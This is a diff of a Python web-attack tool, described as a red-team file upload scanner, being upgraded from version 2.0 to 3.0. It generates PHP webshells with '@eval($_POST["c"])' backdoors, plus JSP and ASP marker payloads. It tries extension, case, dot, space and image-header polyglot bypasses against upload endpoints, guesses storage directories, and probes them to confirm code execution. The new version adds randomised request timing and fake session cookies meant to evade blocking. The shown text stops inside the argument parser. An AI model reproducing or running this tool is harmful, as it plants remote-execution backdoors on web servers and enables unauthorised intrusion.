@@ -1,8 +1,8 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-红队文件上传漏洞探测工具 v2.0
-用于自动探测文件上传接口的高危缺陷
+红队文件上传漏洞探测工具 v3.0
+专业红队工具 - 用于自动探测文件上传接口的高危缺陷
 """
 
 import requests
@@ -11,25 +11,30 @@ import os
 import time
 import argparse
 import json
-import urllib.parse
+import random
+import string
 from urllib.parse import urljoin, urlparse, unquote, quote
 
-# 禁用SSL警告
 requests.packages.urllib3.disable_warnings()
 
 class UploadScanner:
-    def __init__(self, target_url, upload_param='file', proxy=None, timeout=10, 
-                 verify_ssl=False, custom_dirs=None, verify_delay=2):
+    def __init__(self, target_url, upload_param='file', proxy=None, timeout=10,
+                 verify_ssl=False, custom_dirs=None, dirs_file=None, verify_delay=2,
+                 cookies=None, headers=None, min_interval=0.5, max_interval=2.0):
         self.target_url = target_url
         self.upload_param = upload_param
         self.timeout = timeout
         self.verify_ssl = verify_ssl
         self.verify_delay = verify_delay
+        self.min_interval = min_interval
+        self.max_interval = max_interval
         self.proxies = {'http': proxy, 'https': proxy} if proxy else None
+        
         self.session = requests.Session()
         self.results = []
         
-        # 默认猜解目录
+        self.VERIFY_MARK = 'vuln_test_confirm_12345'
+        
         self.default_dirs = [
             'upload', 'uploads', 'uploaded', 'Upload', 'Uploads',
             'files', 'Files', 'file', 'File',
@@ -53,81 +58,121 @@ class UploadScanner:
             'v2/upload', 'v2/uploads',
         ]
         
-        # 合并自定义目录
         self.guess_dirs = self.default_dirs.copy()
+        
         if custom_dirs:
             for d in custom_dirs:
                 if d not in self.guess_dirs:
                     self.guess_dirs.append(d)
         
-        # 上传失败提示关键词
+        if dirs_file and os.path.exists(dirs_file):
+            self._load_dirs_from_file(dirs_file)
+        
         self.failure_keywords = [
-            '失败', 'fail', 'error', '错误',
-            '不允许', 'not allowed', 'forbidden',
-            '无效', 'invalid', '非法',
-            '超过大小', 'exceed', 'too large',
-            '类型', 'type', '格式', 'format',
-            '拒绝', 'reject', 'deny',
-            '无法上传', 'cannot upload', 'failed to upload',
-            '文件被阻止', 'file blocked',
-            '文件类型', 'file type',
-            '文件扩展名', 'extension',
+            '上传失败', 'upload failed', 'upload fail', 'failed to upload',
+            '不允许上传', 'not allowed', 'forbidden', 'permission denied',
+            '文件类型', 'file type', 'invalid type', 'type not allowed',
+            '文件格式', 'file format', 'invalid format',
+            '文件扩展名', 'extension', 'invalid extension',
+            '文件被拒绝', 'file rejected', 'rejected',
+            '无法保存', 'cannot save', 'save failed',
+            '超过大小', 'too large', 'exceed', 'size limit',
+            '非法文件', 'illegal file', 'malicious',
+            '检测到', 'detected', 'blocked',
         ]
         
-        # 上传成功提示关键词
         self.success_keywords = [
-            '成功', 'success', 'ok',
-            '完成', 'complete', 'done',
-            '上传', 'uploaded',
-            '保存', 'saved', 'stored',
-            '路径', 'path', 'url', 'location',
+            '上传成功', 'upload success', 'upload successful', 'successfully uploaded',
+            '上传完成', 'upload complete', 'upload completed',
+            '文件已保存', 'file saved', 'saved successfully',
+            '上传路径', 'upload path', 'file path',
+            '访问地址', 'access url', 'download url',
+            '上传ok', 'upload ok', 'upload: ok',
         ]
         
+        if cookies:
+            if isinstance(cookies, dict):
+                self.session.cookies.update(cookies)
+            elif isinstance(cookies, str):
+                self._parse_cookie_string(cookies)
+        
+        if headers:
+            self.session.headers.update(headers)
+    
+    def _load_dirs_from_file(self, filepath):
+        """从文件加载自定义目录列表"""
+        try:
+            with open(filepath, 'r', encoding='utf-8') as f:
+                for line in f:
+                    line = line.strip()
+                    if line and not line.startswith('#'):
+                        line = line.rstrip('/')
+                        if line not in self.guess_dirs:
+                            self.guess_dirs.append(line)
+            print(f"[*] 从文件加载了目录列表: {filepath}")
+        except Exception as e:
+            print(f"[-] 加载目录文件失败: {e}")
+    
+    def _parse_cookie_string(self, cookie_string):
+        """解析Cookie字符串"""
+        cookies = {}
+        for item in cookie_string.split(';'):
+            item = item.strip()
+            if '=' in item:
+                key, value = item.split('=', 1)
+                cookies[key.strip()] = value.strip()
+        self.session.cookies.update(cookies)
+    
+    def generate_random_session(self):
+        """生成随机Session/Cookie，用于绕过某些限制"""
+        random_suffix = ''.join(random.choices(string.ascii_lowercase + string.digits, k=8))
+        
+        common_cookies = {
+            'PHPSESSID': ''.join(random.choices(string.hexdigits.lower(), k=26)),
+            'JSESSIONID': ''.join(random.choices(string.hexdigits.upper(), k=32)) + f'.{random_suffix}',
+            'ASP.NET_SessionId': ''.join(random.choices(string.ascii_lowercase + string.digits, k=24)),
+            'session': ''.join(random.choices(string.hexdigits.lower(), k=32)),
+            'token': ''.join(random.choices(string.hexdigits.lower(), k=40)),
+            'csrf_token': ''.join(random.choices(string.ascii_letters + string.digits, k=32)),
+        }
+        
+        for key, value in common_cookies.items():
+            if key not in self.session.cookies:
+                self.session.cookies[key] = value
+        
+        print(f"[*] 已生成随机Session/Cookie")
+    
+    def random_wait(self):
+        """随机等待一段时间"""
+        wait_time = random.uniform(self.min_interval, self.max_interval)
+        time.sleep(wait_time)
+    
     def normalize_url(self, base_url, path):
-        """
-        完善的URL拼接和特殊字符处理
-        """
-        # 解码URL编码的路径
+        """完善的URL拼接和特殊字符处理"""
         path = unquote(path)
         
-        # 如果已经是完整URL，直接返回（先编码特殊字符）
         if path.startswith(('http://', 'https://')):
-            # 解析URL并重新编码路径部分
             parsed = urlparse(path)
-            # 确保路径中的特殊字符被正确编码，但保留已编码的 %XX
             encoded_path = quote(parsed.path, safe='/%+')
-            # 重新构建URL
             new_path = parsed._replace(path=encoded_path)
             return new_path.geturl()
         
-        # 处理路径
-        # 移除多余的斜杠
         path = re.sub(r'/+', '/', path)
         
-        # 处理特殊字符：空格、中文等需要编码
-        # 但保留路径分隔符 / 和已编码的 %XX
         def encode_special_chars(match):
             char = match.group(0)
-            # 如果是已编码的 %XX，保持不变
             if re.match(r'%[0-9A-Fa-f]{2}', char):
                 return char
-            # 否则编码
             return quote(char, safe='')
         
-        # 编码路径中的特殊字符（除了 / 和 %）
         path = re.sub(r'[^a-zA-Z0-9_./%\-]+', encode_special_chars, path)
         
-        # 获取基础URL的路径
         parsed_base = urlparse(base_url)
         base_path = parsed_base.path
         
-        # 如果是绝对路径（以 / 开头）
         if path.startswith('/'):
-            # 相对于域名
             result = f'{parsed_base.scheme}://{parsed_base.netloc}{path}'
         else:
-            # 相对路径，相对于当前目录
-            # 获取当前目录（去掉文件名）
             if base_path and not base_path.endswith('/'):
                 base_dir = os.path.dirname(base_path)
                 if not base_dir.endswith('/'):
@@ -135,9 +180,7 @@ class UploadScanner:
             else:
                 base_dir = base_path if base_path else '/'
             
-            # 拼接路径
             full_path = urljoin(base_dir, path)
-            # 移除多余的斜杠
             full_path = re.sub(r'/+', '/', full_path)
             
             result = f'{parsed_base.scheme}://{parsed_base.netloc}{full_path}'
@@ -145,9 +188,7 @@ class UploadScanner:
         return result
     
     def parse_json_response(self, response_text):
-        """
-        解析JSON响应，提取实际文件名和路径
-        """
+        """解析JSON响应，提取实际文件名和路径"""
         extracted = {
             'filenames': [],
             'paths': [],
@@ -156,42 +197,37 @@ class UploadScanner:
         }
         
         try:
-            # 尝试解析JSON
             data = json.loads(response_text)
             
-            # 递归查找关键字段
             def find_fields(obj, prefix=''):
                 if isinstance(obj, dict):
                     for key, value in obj.items():
                         key_lower = key.lower()
                         
-                        # 检查成功字段
                         if key_lower in ['success', 'status', 'code', 'result']:
                             if isinstance(value, bool):
                                 extracted['success'] = value
                             elif isinstance(value, (int, str)):
-                                # 常见的成功状态码
-                                if str(value) in ['1', '200', '0', 'success', 'ok', 'true']:
+                                if str(value) in ['1', '200', '0', 'success', 'ok', 'true', 'True']:
                                     extracted['success'] = True
-                                else:
+                                elif str(value) in ['0', '400', '403', '500', 'error', 'fail', 'false', 'False']:
                                     extracted['success'] = False
                         
-                        # 查找文件名相关字段
-                        filename_keys = ['filename', 'file_name', 'name', 'savename', 'save_name', 'realname', 'real_name']
+                        filename_keys = ['filename', 'file_name', 'name', 'savename', 'save_name', 
+                                        'realname', 'real_name', 'stored_name', 'new_name']
                         if key_lower in filename_keys and isinstance(value, str) and value:
                             extracted['filenames'].append(value)
                         
-                        # 查找路径相关字段
-                        path_keys = ['path', 'filepath', 'file_path', 'savepath', 'save_path', 'dir', 'directory']
+                        path_keys = ['path', 'filepath', 'file_path', 'savepath', 'save_path', 
+                                    'dir', 'directory', 'stored_path', 'relative_path']
                         if key_lower in path_keys and isinstance(value, str) and value:
                             extracted['paths'].append(value)
                         
-                        # 查找URL相关字段
-                        url_keys = ['url', 'link', 'href', 'src', 'location', 'access_url', 'download_url']
+                        url_keys = ['url', 'link', 'href', 'src', 'location', 'access_url', 
+                                   'download_url', 'full_url', 'view_url']
                         if key_lower in url_keys and isinstance(value, str) and value:
                             extracted['urls'].append(value)
                         
-                        # 递归处理
                         find_fields(value, f'{prefix}.{key}')
                         
                 elif isinstance(obj, list):
@@ -200,12 +236,10 @@ class UploadScanner:
             
             find_fields(data)
             
-            # 如果JSON中有 data 字段，通常包含实际数据
             if 'data' in data and isinstance(data['data'], (dict, list)):
                 find_fields(data['data'], 'data')
             
         except json.JSONDecodeError:
-            # 不是纯JSON，但可能包含JSON片段
             json_pattern = r'\{[^{}]*"[^"]*"[^}]*\}'
             matches = re.findall(json_pattern, response_text)
             for match in matches:
@@ -215,9 +249,9 @@ class UploadScanner:
                         if isinstance(obj, dict):
                             for key, value in obj.items():
                                 key_lower = key.lower()
-                                if key_lower in ['filename', 'file_name', 'name'] and isinstance(value, str):
+                                if key_lower in ['filename', 'file_name', 'name', 'savename'] and isinstance(value, str):
                                     extracted['filenames'].append(value)
-                                if key_lower in ['path', 'url', 'link'] and isinstance(value, str):
+                                if key_lower in ['path', 'url', 'link', 'href', 'src'] and isinstance(value, str):
                                     extracted['paths'].append(value)
                                     extracted['urls'].append(value)
                                 check_fragment(value)
@@ -231,29 +265,18 @@ class UploadScanner:
         return extracted
     
     def extract_actual_filenames(self, response, original_filename):
-        """
-        从响应中提取实际保存的文件名
-        很多系统会重命名上传的文件（如添加时间戳、随机字符串等）
-        """
+        """从响应中提取实际保存的文件名"""
         filenames = []
         text = response.text
         
-        # 1. 尝试解析JSON响应
         json_data = self.parse_json_response(text)
         filenames.extend(json_data['filenames'])
         
-        # 2. 从HTML/文本中提取可能的实际文件名
-        # 模式：各种路径或文件名格式
         patterns = [
-            # 查找文件名（包含扩展名）
-            r'(?:文件名|filename|savename|保存名|实际名)[\"\'\s:：]*([a-zA-Z0-9_\-./]+\.[a-zA-Z0-9]+)',
-            # 查找路径中的文件名
+            r'(?:文件名|filename|savename|保存名|实际名|存储名)[\"\'\s:：]*([a-zA-Z0-9_\-./]+\.[a-zA-Z0-9]+)',
             r'[\"\'\s]([a-zA-Z0-9_\-]+_\d{8,}_[a-zA-Z0-9]+\.[a-zA-Z0-9]+)[\"\'\s]',
-            # 时间戳格式的文件名
             r'[\"\'\s](\d{10,14}_[a-zA-Z0-9_\-]+\.[a-zA-Z0-9]+)[\"\'\s]',
-            # UUID格式的文件名
             r'[\"\'\s]([0-9a-f]{8}[-_]?[0-9a-f]{4}[-_]?[0-9a-f]{4}[-_]?[0-9a-f]{4}[-_]?[0-9a-f]{12}\.[a-zA-Z0-9]+)[\"\'\s]',
-            # 查找原始文件名的变体（可能被重命名）
             r'[\"\'\s]([a-zA-Z0-9_\-]*' + re.escape(os.path.splitext(original_filename)[0]) + r'[a-zA-Z0-9_\-]*\.[a-zA-Z0-9]+)[\"\'\s]',
         ]
         
@@ -261,41 +284,30 @@ class UploadScanner:
             matches = re.findall(pattern, text, re.IGNORECASE)
             for match in matches:
                 if match and match not in filenames:
-                    # 排除明显不是文件名的内容
                     if not any(x in match.lower() for x in ['javascript:', 'mailto:', 'http://', 'https://', 'www.']):
                         filenames.append(match)
         
-        # 3. 从JSON提取的paths和urls中提取文件名
         for path in json_data['paths'] + json_data['urls']:
-            # 从路径中提取最后一个组件作为文件名
             filename = os.path.basename(path)
             if filename and '.' in filename and filename not in filenames:
                 filenames.append(filename)
         
-        # 4. 去重并添加原始文件名作为备选
         if original_filename not in filenames:
             filenames.append(original_filename)
         
         return filenames
     
     def check_upload_success(self, response):
-        """
-        增强的上传成功判断逻辑
-        同时检查状态码和响应内容中的失败/成功提示
-        """
+        """增强的上传成功判断逻辑"""
         status_code = response.status_code
         text = response.text.lower()
         
-        # 1. 先检查JSON响应中的success字段
         json_data = self.parse_json_response(response.text)
         if json_data['success'] is not None:
             return json_data['success']
         
-        # 2. 检查失败关键词（优先级更高）
         for keyword in self.failure_keywords:
             if keyword.lower() in text:
-                # 排除包含 "success" 但也包含 "failed to detect success" 这类情况
-                # 检查是否有明确的失败信息
                 fail_patterns = [
                     r'upload.*fail', r'fail.*upload',
                     r'upload.*error', r'error.*upload',
@@ -303,30 +315,29 @@ class UploadScanner:
                     r'invalid.*type', r'type.*invalid',
                     r'file.*reject', r'reject.*file',
                     r'cannot.*upload', r'unable.*upload',
+                    r'extension.*not', r'not.*extension',
+                    r'file.*block', r'block.*file',
+                    r'type.*not.*allow', r'not.*allow.*type',
                 ]
                 for pattern in fail_patterns:
                     if re.search(pattern, text):
                         return False
         
-        # 3. 检查成功关键词
         for keyword in self.success_keywords:
             if keyword.lower() in text:
-                # 检查是否有明确的成功信息
                 success_patterns = [
                     r'upload.*success', r'success.*upload',
                     r'upload.*complete', r'complete.*upload',
                     r'file.*save', r'save.*file',
                     r'path.*:', r'url.*:',
                     r'上传.*成功', r'成功.*上传',
+                    r'successfully.*upload', r'upload.*successfully',
                 ]
                 for pattern in success_patterns:
                     if re.search(pattern, text):
                         return True
         
-        # 4. 根据状态码判断
-        # 通常认为这些状态码可能表示成功
         success_codes = [200, 201, 202, 204, 301, 302, 303, 307]
-        # 通常认为这些状态码表示失败
         failure_codes = [400, 401, 403, 404, 405, 413, 415, 500, 501, 502, 503]
         
         if status_code in failure_codes:
@@ -334,39 +345,27 @@ class UploadScanner:
         elif status_code in success_codes:
             return True
         
-        # 默认：状态码不在已知列表中，保守返回False
         return False
     
     def extract_all_paths(self, response, original_filename, actual_filenames=None):
-        """
-        从响应中提取所有可能的上传路径
-        包括JSON解析、HTML提取、目录猜解等
-        """
+        """从响应中提取所有可能的上传路径"""
         paths = []
         text = response.text
         
-        # 1. 解析JSON响应
         json_data = self.parse_json_response(text)
         
-        # 添加JSON中的URLs
         for url in json_data['urls']:
             if url and url not in paths:
                 paths.append(url)
         
-        # 添加JSON中的paths
         for path in json_data['paths']:
             if path and path not in paths:
                 paths.append(path)
         
-        # 2. 从HTML/文本中提取路径
-        # 更全面的模式
         html_patterns = [
-            # src/href 属性
-            r'(?:src|href|data-src|data-href)[\"\']([^\"\']*?(?:\.php|\.php5|\.phtml|\.jsp|\.jspx|\.asp|\.aspx|\.gif|\.jpg|\.jpeg|\.png|\.webp|\.bmp))[\"\']',
-            # 独立的URL/路径
-            r'(https?://[^\s\"\'<>]+?\.(?:php|php5|phtml|jsp|jspx|asp|aspx|gif|jpg|jpeg|png|webp))',
-            r'(/[^\s\"\'<>]+?\.(?:php|php5|phtml|jsp|jspx|asp|aspx|gif|jpg|jpeg|png|webp))',
-            # 中文提示中的路径
+            r'(?:src|href|data-src|data-href)[\"\']([^\"\']*?(?:\.php|\.php5|\.phtml|\.jsp|\.jspx|\.asp|\.aspx|\.gif|\.jpg|\.jpeg|\.png|\.webp|\.bmp|\.txt))[\"\']',
+            r'(https?://[^\s\"\'<>]+?\.(?:php|php5|phtml|jsp|jspx|asp|aspx|gif|jpg|jpeg|png|webp|txt))',
+            r'(/[^\s\"\'<>]+?\.(?:php|php5|phtml|jsp|jspx|asp|aspx|gif|jpg|jpeg|png|webp|txt))',
             r'(?:路径|地址|访问|下载)[^\n]*?([a-zA-Z0-9_\-/.]+\.[a-zA-Z0-9]+)',
             r'(?:file|path|url|link)[^\n]*?([a-zA-Z0-9_\-/.]+\.[a-zA-Z0-9]+)',
         ]
@@ -375,25 +374,19 @@ class UploadScanner:
             matches = re.findall(pattern, text, re.IGNORECASE)
             for match in matches:
                 if isinstance(match, str):
-                    # 排除明显不是路径的内容
-                    if not any(x in match.lower() for x in ['javascript:', 'mailto:', '#', 'jquery', 'vue', 'react', 'angular']):
+                    if not any(x in match.lower() for x in ['javascript:', 'mailto:', '#', 'jquery', 'vue', 'react', 'angular', 'bootstrap']):
                         if match not in paths:
                             paths.append(match)
         
-        # 3. 使用实际文件名进行目录猜解
         filenames_to_use = actual_filenames if actual_filenames else [original_filename]
         
         for filename in filenames_to_use:
-            # 直接使用文件名
             if filename not in paths:
                 paths.append(filename)
             
-            # 结合猜解目录
             for directory in self.guess_dirs:
-                # 格式化目录路径
                 dir_path = directory.rstrip('/')
                 
-                # 各种路径组合
                 combinations = [
                     f'{dir_path}/{filename}',
                     f'/{dir_path}/{filename}',
@@ -405,15 +398,13 @@ class UploadScanner:
                     if combo not in paths:
                         paths.append(combo)
         
-        # 4. 从响应头中提取（如 Location, Content-Location 等）
-        for header_name in ['Location', 'Content-Location', 'X-Location']:
+        for header_name in ['Location', 'Content-Location', 'X-Location', 'X-File-URL']:
             if header_name in response.headers:
                 header_value = response.headers[header_name]
                 if header_value and header_value not in paths:
                     paths.append(header_value)
         
-        # 5. 去重
-        paths = list(dict.fromkeys(paths))  # 保持顺序的去重
+        paths = list(dict.fromkeys(paths))
         
         return paths
     
@@ -421,12 +412,13 @@ class UploadScanner:
         """生成各种绕过载荷"""
         payloads = []
         
-        # Webshell 内容
-        php_shell = '<?php echo md5("uploaded"); @eval($_POST["c"]);?>'
-        jsp_shell = '<% out.println(md5("uploaded")); %>'
-        asp_shell = '<%=md5("uploaded")%>'
+        php_shell = f'<?php echo "{self.VERIFY_MARK}"; @eval($_POST["c"]);?>'
+        jsp_shell = f'<% out.println("{self.VERIFY_MARK}"); %>'
+        asp_shell = f'<% Response.Write("{self.VERIFY_MARK}") %>'
         
-        # 基础危险扩展名
+        php_comment_shell = f'<?php /* shell */ echo "{self.VERIFY_MARK}"; @eval($_POST["c"]);?>'
+        php_newline_shell = f'\n<?php echo "{self.VERIFY_MARK}"; @eval($_POST["c"]);?>'
+        
         dangerous_exts = [
             ('php', php_shell, 'application/x-php'),
             ('php5', php_shell, 'application/x-php'),
@@ -447,7 +439,6 @@ class UploadScanner:
             ('asa', asp_shell, 'application/x-asp'),
         ]
         
-        # 双扩展名绕过
         dual_exts = [
             ('php.jpg', php_shell, 'image/jpeg'),
             ('php.png', php_shell, 'image/png'),
@@ -463,14 +454,12 @@ class UploadScanner:
             ('aspx.jpg', asp_shell, 'image/jpeg'),
         ]
         
-        # 三扩展名绕过
         triple_exts = [
             ('jpg.php.jpg', php_shell, 'image/jpeg'),
             ('png.php.png', php_shell, 'image/png'),
             ('gif.php.gif', php_shell, 'image/gif'),
         ]
         
-        # 大小写绕过
         case_exts = [
             ('Php', php_shell, 'application/x-php'),
             ('PHP', php_shell, 'application/x-php'),
@@ -487,7 +476,6 @@ class UploadScanner:
             ('ASP', asp_shell, 'application/x-asp'),
         ]
         
-        # 空格绕过
         space_exts = [
             ('php ', php_shell, 'application/x-php'),
             ('php5 ', php_shell, 'application/x-php'),
@@ -495,7 +483,6 @@ class UploadScanner:
             ('php5 .jpg', php_shell, 'image/jpeg'),
         ]
         
-        # 点绕过
         dot_exts = [
             ('php.', php_shell, 'application/x-php'),
             ('php5.', php_shell, 'application/x-php'),
@@ -505,7 +492,6 @@ class UploadScanner:
             ('php.jpg..', php_shell, 'image/jpeg'),
         ]
         
-        # 组合所有基础载荷
         for name, content, mime in dangerous_exts:
             payloads.append({
                 'name': f'payload.{name}',
@@ -560,54 +546,62 @@ class UploadScanner:
                 'type': 'dot_bypass'
             })
         
-        # 图片马载荷
-        # GIF89a 头
         gif_magic = b'GIF89a\x01\x00\x01\x00\x80\x01\x00\x00\x00\x00\xff\xff\xff'
-        # JPG 头
         jpg_magic = b'\xff\xd8\xff\xe0\x00\x10JFIF'
-        # PNG 头
         png_magic = b'\x89PNG\r\n\x1a\n'
-        # BMP 头
         bmp_magic = b'BM'
         
-        # GIF 图片马
         payloads.append({
             'name': 'shell.gif',
-            'content': gif_magic + b'\n' + php_shell.encode(),
+            'content': gif_magic + php_newline_shell.encode(),
             'mime': 'image/gif',
             'ext': 'gif',
             'type': 'image_shell_gif'
         })
         
         payloads.append({
+            'name': 'shell.gif',
+            'content': gif_magic + b'\n/* GIF Image */\n' + php_comment_shell.encode(),
+            'mime': 'image/gif',
+            'ext': 'gif',
+            'type': 'image_shell_gif_comment'
+        })
+        
+        payloads.append({
             'name': 'shell.php.gif',
-            'content': gif_magic + b'\n' + php_shell.encode(),
+            'content': gif_magic + php_newline_shell.encode(),
             'mime': 'image/gif',
             'ext': 'php.gif',
             'type': 'image_shell_gif_dual'
         })
         
-        # JPG 图片马
         payloads.append({
             'name': 'shell.jpg',
-            'content': jpg_magic + b'\n' + php_shell.encode(),
+            'content': jpg_magic + php_newline_shell.encode(),
             'mime': 'image/jpeg',
             'ext': 'jpg',
             'type': 'image_shell_jpg'
         })
         
         payloads.append({
+            'name': 'shell.jpg',
+            'content': jpg_magic + b'\xFF\xFE\x00\x00' + php_comment_shell.encode(),
+            'mime': 'image/jpeg',
+            'ext': 'jpg',
+            'type': 'image_shell_jpg_comment'
+        })
+        
+        payloads.append({
             'name': 'shell.php.jpg',
-            'content': jpg_magic + b'\n' + php_shell.encode(),
+            'content': jpg_magic + php_newline_shell.encode(),
             'mime': 'image/jpeg',
             'ext': 'php.jpg',
             'type': 'image_shell_jpg_dual'
         })
         
-        # PNG 图片马
         payloads.append({
             'name': 'shell.png',
-            'content': png_magic + b'\n' + php_shell.encode(),
+            'content': png_magic + php_newline_shell.encode(),
             'mime': 'image/png',
             'ext': 'png',
             'type': 'image_shell_png'
@@ -615,7 +609,7 @@ class UploadScanner:
         
         payloads.append({
             'name': 'shell.php.png',
-            'content': png_magic + b'\n' + php_shell.encode(),
+            'content': png_magic + php_newline_shell.encode(),
             'mime': 'image/png',
             'ext': 'php.png',
             'type': 'image_shell_png_dual'
@@ -631,7 +625,8 @@ class UploadScanner:
             }
             
             data = {
-                'submit': 'upload'
+                'submit': 'upload',
+                'Upload': 'Submit'
             }
             
             response = self.session.post(
@@ -659,21 +654,20 @@ class UploadScanner:
     def verify_execution(self, possible_paths):
         """
         验证文件是否被解析执行
-        访问前添加延时
+        带随机间隔，不一次性请求所有路径
         """
         success_paths = []
         
-        # 等待服务器处理文件
         if self.verify_delay > 0:
-            print(f"    [*] 等待 {self.verify_delay} 秒后验证执行...")
+            print(f"    [*] 等待 {self.verify_delay} 秒让服务器处理文件...")
             time.sleep(self.verify_delay)
         
-        for path in possible_paths:
+        total = len(possible_paths)
+        for i, path in enumerate(possible_paths, 1):
             try:
-                # 使用完善的URL拼接
                 full_url = self.normalize_url(self.target_url, path)
                 
-                print(f"    [*] 尝试访问: {full_url}")
+                print(f"    [*] 验证 ({i}/{total}): {full_url[:80]}{'...' if len(full_url) > 80 else ''}")
                 
                 response = self.session.get(
                     full_url,
@@ -682,8 +676,7 @@ class UploadScanner:
                     proxies=self.proxies
                 )
                 
-                check_md5 = '1a79a4d60de6718e8e5b326e338ae533'
-                if check_md5 in response.text or check_md5.lower() in response.text.lower():
+                if self.VERIFY_MARK in response.text:
                     print(f"    [+] 代码执行确认!")
                     success_paths.append({
                         'url': full_url,
@@ -691,27 +684,58 @@ class UploadScanner:
                         'response_preview': response.text[:200] if len(response.text) > 200 else response.text
                     })
                 
+                if i < total:
+                    self.random_wait()
+                
             except Exception as e:
                 print(f"    [-] 访问失败: {str(e)[:50]}")
                 continue
         
         return success_paths
     
+    def initial_access(self):
+        """首次访问目标，获取Session和Cookie"""
+        print(f"[*] 初始化访问目标，获取Session...")
+        
+        try:
+            response = self.session.get(
+                self.target_url,
+                timeout=self.timeout,
+                verify=self.verify_ssl,
+                proxies=self.proxies
+            )
+            
+            if self.session.cookies:
+                print(f"    [+] 获得Cookie: {dict(self.session.cookies)}")
+            
+            return response
+        except Exception as e:
+            print(f"    [-] 初始访问失败: {e}")
+            return None
+    
     def scan(self):
         """执行完整的扫描流程"""
-        print(f"{'='*60}")
-        print(f"红队文件上传漏洞探测工具 v2.0")
-        print(f"{'='*60}")
+        print(f"\n{'='*70}")
+        print(f"  红队文件上传漏洞探测工具 v3.0")
+        print(f"{'='*70}")
         print(f"[*] 目标URL: {self.target_url}")
         print(f"[*] 上传参数: {self.upload_param}")
         print(f"[*] 验证延时: {self.verify_delay} 秒")
+        print(f"[*] 请求间隔: {self.min_interval}-{self.max_interval} 秒")
         print(f"[*] 猜解目录: {len(self.guess_dirs)} 个")
-        print(f"{'='*60}")
-        print(f"[*] 生成攻击载荷...")
+        print(f"[*] 验证标记: {self.VERIFY_MARK}")
+        print(f"{'='*70}")
         
+        self.initial_access()
+        
+        if not self.session.cookies:
+            print(f"[*] 未获取到Cookie，尝试生成随机Session...")
+            self.generate_random_session()
+        
+        print(f"[*] 生成攻击载荷...")
         payloads = self.generate_payloads()
         print(f"[*] 共生成 {len(payloads)} 个攻击载荷")
-        print(f"{'='*60}")
+        print(f"{'='*70}")
         
         total = len(payloads)
         success_count = 0
@@ -729,25 +753,23 @@ class UploadScanner:
             response = result['response']
             print(f"    [+] 上传请求完成，状态码: {response.status_code}")
             
-            # 增强的成功判断
             is_success = self.check_upload_success(response)
             
             if not is_success:
                 print(f"    [-] 检测到上传失败提示，跳过验证")
-                # 显示响应预览帮助调试
-                if len(response.text) > 100:
-                    print(f"    [-] 响应预览: {response.text[:100]}...")
+                if len(response.text) > 150:
+                    print(f"    [-] 响应预览: {response.text[:150]}...")
+                else:
+                    print(f"    [-] 响应: {response.text}")
                 continue
             
             print(f"    [+] 上传可能成功，开始提取路径...")
             
-            # 提取实际文件名（可能被系统重命名）
             actual_filenames = self.extract_actual_filenames(response, payload['name'])
             
             if len(actual_filenames) > 1:
                 print(f"    [*] 发现可能的实际文件名: {actual_filenames}")
             
-            # 提取所有可能的路径
             possible_paths = self.extract_all_paths(
                 response, 
                 payload['name'], 
@@ -757,9 +779,8 @@ class UploadScanner:
             if possible_paths:
                 print(f"    [*] 发现 {len(possible_paths)} 个可能的访问路径")
                 if len(possible_paths) > 0:
-                    print(f"    [*] 前5个路径: {possible_paths[:5]}")
+                    print(f"    [*] 前3个路径: {possible_paths[:3]}")
                 
-                # 验证执行
                 exec_results = self.verify_execution(possible_paths)
                 
                 if exec_results:
@@ -785,37 +806,54 @@ class UploadScanner:
             else:
                 print(f"    [-] 未能从响应中提取任何路径")
             
-            # 延迟避免被封
-            time.sleep(0.3)
+            print(f"    [*] 等待后继续下一个测试...")
+            self.random_wait()
         
-        print(f"\n{'='*60}")
+        print(f"\n{'='*70}")
         print(f"扫描完成!")
-        print(f"{'='*60}")
+        print(f"{'='*70}")
         print(f"[*] 共测试 {len(payloads)} 个载荷")
         print(f"[*] 发现 {success_count} 个可利用的上传漏洞")
         
         if self.results:
             print(f"\n[!] 漏洞列表:")
             for i, result in enumerate(self.results, 1):
-                print(f"  {i}. [{result['type']}]")
+                print(f"\n  {i}. [{result['type']}]")
                 print(f"     原始文件名: {result['original_filename']}")
                 print(f"     访问URL: {result['url']}")
         
-        print(f"\n{'='*60}")
+        print(f"\n{'='*70}")
         return self.results
 
 
 def main():
     parser = argparse.ArgumentParser(
-        description='红队文件上传漏洞探测工具 v2.0',
+        description='红队文件上传漏洞探测工具 v3.0',
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog='''
 示例用法:
-  python3 upload_scanner.py -u http://target.com/upload.php
-  python3 upload_scanner.py -u http://target.com/upload -p upfile
-  python3 upload_scanner.py -u http://target.com/upload --proxy http://127.0.0.1:8080
-  python3 upload_scanner.py -u http://target.com/upload --custom-dirs mydir images2
-  python3 upload_scanner.py -u http://target.com/upload --verify-delay 3
+  基础扫描:
+    python3 upload_scanner.py -u http://target.com/upload.php
+
+  带Cookie:
+    python3 upload_scanner.py -u http://target.com/upload -c "PHPSESSID=abc123; token=xyz"
+
+  从文件加载目录列表:
+    python3 upload_scanner.py -u http://target.com/upload -f dirs.txt
+
+  自定义请求间隔:
+    python3 upload_scanner.py -u http://target.com/upload --min-interval 1 --max-interval 3
+
+  完整参数:
+    python3 upload_scanner.py 
+        -u http://target.com/api/upload 
+        -p upfile 
+        -c "JSESSIONID=ABC123; csrf_token=XYZ"
+        -f my_dirs.txt 
+        --custom-dirs private_uploads temp_files
+        --verify-delay 3
+        --min-interval 0.5
+        --max-interval 2.0
         '''
     )
     
@@ -824,10 +862,31 @@ def main():
     parser.add_argument('--proxy', help='代理地址 (如: http://127.0.0.1:8080)')
     parser.add_argument('--timeout', type=int, default=10, help='请求超时时间 (默认: 10秒)')
     parser.add_argument('--ssl-verify', action='store_true', help='验证SSL证书 (默认: False)')
-    parser.add_argument('--custom-dirs', nargs='+', help='自定义猜解目录，多个目录用空格分隔')
-    parser.add_argument('--verify-delay', type=int, default=2, help='上传后验证执行前的延迟秒数 (默认: 2秒)')
+    
+    parser.add_argument('-f', '--dirs-file', help='从文件加载自定义猜解目录，每行一个')
+    parser.add_argument('--custom-dirs', nargs='+', help='命令行自定义猜解目录，多个用空格分隔')
+    
+    parser.add_argument('-c', '--cookie', help='Cookie字符串，如: "PHPSESSID=abc; token=xyz"')
+    parser.add_argument('-H', '--header', action='append', help='自定义请求头，可多次使用，如: -H "User-Agent: xxx"')
+    
+    parser.add_argument('--verify-delay', type=int, default=2, help='上传后验证前的延迟秒数 (默认: 2)')
+    parser.add_argument('--min-interval', type=float, default=0.5, help='请求最小间隔秒数 (默认: 0.5)')
